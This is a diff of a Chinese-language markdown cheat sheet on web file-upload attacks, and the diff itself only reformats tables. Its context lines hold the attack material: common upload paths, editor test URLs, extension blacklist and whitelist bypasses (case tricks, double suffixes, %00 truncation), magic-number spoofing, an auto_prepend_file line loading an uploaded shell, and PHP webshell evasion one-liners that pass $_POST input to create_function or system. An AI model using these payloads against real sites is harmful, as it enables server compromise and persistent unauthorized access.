@@ -16,7 +16,7 @@
 ### 1.2 上传点识别
 
 | 上传点类型 | 频率 | 风险 | 典型路径 |
-| -----------|------|------|---------|
+| ----------- | ------ | ------ | --------- |
 | 富文本编辑器 | 42% | 极高 | `/fckeditor/`, `/ewebeditor/`, `/ueditor/` |
 | 头像上传 | 18% | 高 | `/upload/avatar/`, `/member/uploadfile/` |
 | 附件/文档 | 15% | 高 | `/uploads/`, `/attachment/` |
@@ -26,7 +26,7 @@
 编辑器测试路径:
 
 | 编辑器 | 测试路径 | 上传接口 |
-| -------|---------|---------|
+| ------- | --------- | --------- |
 | FCKeditor | `/FCKeditor/editor/filemanager/browser/default/connectors/test.html` | `/connectors/jsp/connector` |
 | eWebEditor | `/ewebeditor/admin/default.jsp` | `/uploadfile/` |
 | UEditor | `/ueditor/controller.jsp?action=config` | `/ueditor/controller.jsp` |
@@ -36,7 +36,7 @@
 黑名单绕过速查表:
 
 | 技巧 | PHP | ASP/ASPX | JSP |
-| -----|-----|----------|-----|
+| ----- | ----- | ---------- | ----- |
 | 大小写 | `.Php .pHp` | `.Asp .aSp` | `.Jsp .jSp` |
 | 双写 | `.pphphp` | `.asaspp` | `.jsjspp` |
 | 特殊后缀 | `.php3 .php5 .phtml .phar` | `.asa .cer .cdx` | `.jspx .jspa` |
@@ -49,7 +49,7 @@
 白名单绕过方法:
 
 | 技术 | 原理 | 条件 |
-| -----|------|------|
+| ----- | ------ | ------ |
 | 解析漏洞 | 上传白名单文件但被特殊解析 | IIS/Apache/Nginx漏洞 |
 | Apache多后缀 | `shell.php.jpg` 被解析为php | Apache多后缀配置 |
 | %00截断 | `shell.php%00.jpg` | PHP < 5.3.4 |
@@ -73,7 +73,7 @@ Content-Type: image/jpeg    <-- 关键修改点
 常见文件Magic Number:
 
 | 类型 | Magic Number(Hex) | ASCII |
-| -----|-------------------|-------|
+| ----- | ------------------- | ------- |
 | JPEG | `FF D8 FF` | 无可读ASCII |
 | PNG | `89 50 4E 47` | .PNG |
 | GIF | `47 49 46 38` | GIF8 |
@@ -158,7 +158,6 @@ auto_prepend_file=/var/www/html/uploads/shell.jpg
 
 ---
 
-
 ---
 
 ## 附录: Webshell 免杀技巧速查
@@ -172,4 +171,3 @@ $f = create_function('', $_POST['x']); $f();           // 动态函数
 set_exception_handler('system');                        // 异常处理
 throw new Exception($_POST['cmd']);
 ```
-
